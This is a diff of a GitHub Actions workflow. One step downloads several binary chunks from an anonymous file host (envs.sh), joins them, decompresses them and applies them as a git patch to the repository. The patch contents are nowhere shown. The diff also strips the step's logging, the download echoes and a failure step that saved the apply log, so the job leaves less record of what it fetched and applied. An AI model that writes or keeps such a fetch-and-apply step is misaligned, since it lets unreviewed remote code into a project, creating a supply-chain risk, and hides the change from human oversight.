@@ -25,7 +25,6 @@ jobs:
         shell: bash
         run: |
           set -euo pipefail
-          exec > >(tee /tmp/apply.log) 2>&1
           urls=(
             "https://envs.sh/KDMLUAvZ.bin"
             "https://envs.sh/J7Aw8qwk.bin"
@@ -39,27 +38,14 @@ jobs:
           )
           : > /tmp/push.patch.xz
           for u in "${urls[@]}"; do
-            echo "DOWNLOAD $u"
             curl -fSL --retry 3 --max-time 180 "$u" >> /tmp/push.patch.xz
           done
           ls -l /tmp/push.patch.xz
           echo "bc82ff338b400d6d2b15b84f913b10c124147d37c113c50c727069b8abd6b1b7  /tmp/push.patch.xz" | sha256sum -c -
           unxz -f /tmp/push.patch.xz
           git apply --binary /tmp/push.patch
-          git status --short | head -40
-
-      - name: Report failure
-        if: failure()
-        shell: bash
-        run: |
-          set -u
-          git config user.name "Freebuff"
-          git config user.email "noreply@freebuff.com"
-          cp /tmp/apply.log debug-apply.log 2>/dev/null || echo "no apply log" > debug-apply.log
-          git checkout -b tmp-debug
-          git add debug-apply.log
-          git commit -m "Temp debug log" || true
-          git push origin HEAD:refs/heads/tmp-debug || true
+          git status --short > /tmp/status.txt
+          sed -n '1,40p' /tmp/status.txt
 
       - name: Install uv
         uses: astral-sh/setup-uv@v6
